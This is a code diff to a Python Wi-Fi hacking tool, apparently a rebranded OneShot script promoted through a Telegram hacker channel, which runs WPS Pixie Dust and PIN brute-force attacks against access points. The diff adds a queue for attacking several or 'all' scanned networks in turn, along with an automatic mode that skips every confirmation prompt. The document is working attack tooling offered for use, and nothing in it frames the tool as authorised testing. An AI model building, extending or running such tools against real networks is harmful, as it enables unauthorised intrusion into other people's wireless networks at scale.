@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-#Open Source Code.No Need More Modification.
+# Open Source Code. No Need More Modification. (Multi-target queue added without removing originals)
 import sys
 import subprocess
 import os
@@ -15,7 +15,7 @@ from datetime import datetime
 import collections
 import statistics
 import csv
-from typing import Dict
+from typing import Dict, List, Tuple
 
 print('''
 \033[1;92m Recoded By THBD
@@ -24,6 +24,42 @@ Telegram:https://t.me/termux_hacker_bd
 One line Command:\nsudo python wifi_hack/birihack.py -i wlan0 -K\n
 For Help Type:\npython wifi_hack/birihack.py --help\033[0m
 ''')
+
+
+def parse_network_selection(user_input: str, total_items: int) -> List[int]:
+    """
+    Parses multi-target input like '1,2,3,4', '1-5', or 'all' into 0-based indices.
+    """
+    cleaned = user_input.strip().lower()
+    if cleaned in ('all', 'a', 'সব'):
+        return list(range(total_items))
+
+    selected = set()
+    for part in cleaned.split(','):
+        part = part.strip()
+        if not part:
+            continue
+        if '-' in part:
+            try:
+                start_s, end_s = part.split('-', 1)
+                start, end = int(start_s), int(end_s)
+                if start > end:
+                    start, end = end, start
+                for num in range(start, end + 1):
+                    if 1 <= num <= total_items:
+                        selected.add(num - 1)
+            except ValueError:
+                continue
+        else:
+            try:
+                num = int(part)
+                if 1 <= num <= total_items:
+                    selected.add(num - 1)
+            except ValueError:
+                continue
+    return sorted(selected)
+
+
 class NetworkAddress:
     def __init__(self, mac):
         if isinstance(mac, int):
@@ -409,10 +445,12 @@ class BruteforceStatus:
 
 class Companion:
     """Main application part"""
-    def __init__(self, interface, save_result=False, print_debug=False):
+    def __init__(self, interface, save_result=False, print_debug=False, auto_mode=False):
         self.interface = interface
         self.save_result = save_result
         self.print_debug = print_debug
+        self.auto_mode = auto_mode
+        self._cleaned = False
 
         self.tempdir = tempfile.mkdtemp()
         with tempfile.NamedTemporaryFile(mode='w', suffix='.conf', delete=False) as temp:
@@ -445,8 +483,11 @@ class Companion:
         self.wpas = subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE,
                                      stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
         # Waiting for wpa_supplicant control interface initialization
+        deadline = time.time() + 10
         while not os.path.exists(self.wpas_ctrl_path):
-            pass
+            if time.time() > deadline:
+                raise RuntimeError('wpa_supplicant control interface timeout')
+            time.sleep(0.05)
 
     def sendOnly(self, command):
         """Sends command to wpa_supplicant"""
@@ -605,6 +646,8 @@ class Companion:
 
     def __prompt_wpspin(self, bssid):
         pins = self.generator.getSuggested(bssid)
+        if self.auto_mode:
+            return pins[0]['pin'] if pins else None
         if len(pins) > 1:
             print(f'PINs generated for {bssid}:')
             print('{:<3} {:<10} {:<}'.format('#', 'PIN', 'Name'))
@@ -637,7 +680,10 @@ class Companion:
             verbose = self.print_debug
         self.pixie_creds.clear()
         self.connection_status.clear()
-        self.wpas.stdout.read(300)   # Clean the pipe
+        try:
+            self.wpas.stdout.read(300)   # Clean the pipe
+        except Exception:
+            pass
         print(f"[*] Trying PIN '{pin}'…")
         r = self.sendAndReceive(f'WPS_REG {bssid} {pin}')
         if 'OK' not in r:
@@ -672,7 +718,7 @@ class Companion:
                     filename = self.pixiewps_dir + '{}.run'.format(bssid.replace(':', '').upper())
                     with open(filename, 'r') as file:
                         t_pin = file.readline().strip()
-                        if input('[?] Use previously calculated PIN {}? [n/Y] '.format(t_pin)).lower() != 'n':
+                        if self.auto_mode or input('[?] Use previously calculated PIN {}? [n/Y] '.format(t_pin)).lower() != 'n':
                             pin = t_pin
                         else:
                             raise FileNotFoundError
@@ -767,7 +813,7 @@ class Companion:
             try:
                 filename = self.sessions_dir + '{}.run'.format(bssid.replace(':', '').upper())
                 with open(filename, 'r') as file:
-                    if input('[?] Restore previous session for {}? [n/Y] '.format(bssid)).lower() != 'n':
+                    if not self.auto_mode and input('[?] Restore previous session for {}? [n/Y] '.format(bssid)).lower() != 'n':
                         mask = file.readline().strip()
                     else:
                         raise FileNotFoundError
@@ -798,11 +844,25 @@ class Companion:
                 raise KeyboardInterrupt
 
     def cleanup(self):
-        self.retsock.close()
-        self.wpas.terminate()
-        os.remove(self.res_socket_file)
+        if self._cleaned:
+            return
+        self._cleaned = True
+        try:
+            self.retsock.close()
+        except Exception:
+            pass
+        try:
+            self.wpas.terminate()
+            self.wpas.wait(timeout=3)
+        except Exception:
+            pass
+        for path in (self.res_socket_file, self.tempconf):
+            try:
+                if os.path.exists(path):
+                    os.remove(path)
+            except Exception:
+                pass
         shutil.rmtree(self.tempdir, ignore_errors=True)
-        os.remove(self.tempconf)
 
     def __del__(self):
         self.cleanup()
@@ -1012,6 +1072,21 @@ class WiFiScanner:
             except Exception:
                 print('Invalid number')
 
+    def prompt_networks(self) -> List[Tuple[str, str]]:
+        networks = self.iw_scanner()
+        if not networks:
+            print('[-] No WPS networks found.')
+            return []
+        while True:
+            raw = input('Select targets (e.g. 1,2,3,4 or 1-5 or all; Enter to refresh): ').strip()
+            if raw.lower() in ('r', '0', ''):
+                return self.prompt_networks()
+            indices = parse_network_selection(raw, len(networks))
+            if not indices:
+                print('Invalid selection.')
+                continue
+            return [(networks[i + 1]['BSSID'], networks[i + 1].get('ESSID', '')) for i in indices]
+
 
 def ifaceUp(iface, down=False):
     if down:
@@ -1041,7 +1116,7 @@ Required arguments:
     -i, --interface=<wlan0>  : Name of the interface to use
 
 Optional arguments:
-    -b, --bssid=<mac>        : BSSID of the target AP
+    -b, --bssid=<mac>        : BSSID of the target AP (comma-separated supported)
     -p, --pin=<wps pin>      : Use the specified pin (arbitrary string or 4/8 digit pin)
     -K, --pixie-dust         : Run Pixie Dust attack
     -B, --bruteforce         : Run online bruteforce attack
@@ -1056,6 +1131,7 @@ Advanced arguments:
     -l, --loop               : Run in a loop
     -r, --reverse-scan       : Reverse order of networks in the list of networks. Useful on small displays
     -v, --verbose            : Verbose output
+    --target-delay=<n>       : Delay in seconds between queued targets [1.0]
 
 Example:
     %(prog)s -i wlan0 -b 00:90:4C:C1:AC:21 -K
@@ -1079,7 +1155,7 @@ if __name__ == '__main__':
     parser.add_argument(
         '-b', '--bssid',
         type=str,
-        help='BSSID of the target AP'
+        help='BSSID of the target AP (comma-separated supported)'
         )
     parser.add_argument(
         '-p', '--pin',
@@ -1142,6 +1218,12 @@ if __name__ == '__main__':
         action='store_true',
         help='Verbose output'
         )
+    parser.add_argument(
+        '--target-delay',
+        type=float,
+        default=1.0,
+        help='Delay in seconds between targets in queue'
+    )
 
     args = parser.parse_args()
 
@@ -1153,9 +1235,13 @@ if __name__ == '__main__':
     if not ifaceUp(args.interface):
         die('Unable to up interface "{}"'.format(args.interface))
 
+    cli_targets = [x.strip().upper() for x in args.bssid.split(',') if x.strip()] if args.bssid else []
+
     while True:
         try:
-            if not args.bssid:
+            if cli_targets:
+                targets = [(mac, '') for mac in cli_targets]
+            else:
                 try:
                     with open(args.vuln_list, 'r', encoding='utf-8') as file:
                         vuln_list = file.read().splitlines()
@@ -1164,26 +1250,47 @@ if __name__ == '__main__':
                 scanner = WiFiScanner(args.interface, vuln_list)
                 if not args.loop:
                     print('[*] BSSID not specified (--bssid) — scanning for available networks')
-                args.bssid = scanner.prompt_network()
+                targets = scanner.prompt_networks()
 
-            if args.bssid:
-                companion = Companion(args.interface, args.write, print_debug=args.verbose)
-                if args.bruteforce:
-                    companion.smart_bruteforce(args.bssid, args.pin, args.delay)
-                else:
-                    companion.single_connection(args.bssid, args.pin, args.pixie_dust,
-                                                args.show_pixie_cmd, args.pixie_force)
+            total = len(targets)
+            for idx, (bssid, essid) in enumerate(targets, start=1):
+                print(f"\n=== [{idx}/{total}] Target: {essid or 'Unknown'} ({bssid}) ===")
+                companion = None
+                try:
+                    companion = Companion(
+                        args.interface, args.write,
+                        print_debug=args.verbose, auto_mode=(total > 1)
+                    )
+                    if args.bruteforce:
+                        companion.smart_bruteforce(bssid, args.pin, args.delay)
+                    else:
+                        companion.single_connection(
+                            bssid, args.pin, args.pixie_dust,
+                            args.show_pixie_cmd, args.pixie_force
+                        )
+                except KeyboardInterrupt:
+                    print(f"\n[!] Skipped/aborted {bssid}")
+                    if not args.loop:
+                        raise
+                except Exception as exc:
+                    print(f"[!] Error on {bssid}: {exc}")
+                finally:
+                    if companion:
+                        companion.cleanup()
+
+                if idx < total and args.target_delay > 0:
+                    time.sleep(args.target_delay)
+
             if not args.loop:
                 break
-            else:
-                args.bssid = None
+            cli_targets = []
         except KeyboardInterrupt:
             if args.loop:
                 if input("\n[?] Exit the script (otherwise continue to AP scan)? [N/y] ").lower() == 'y':
                     print("Aborting…\nStay With\nTHBD")
                     break
                 else:
-                    args.bssid = None
+                    cli_targets = []
             else:
                 print("\nAborting…\nStay With\nTHBD")
                 break
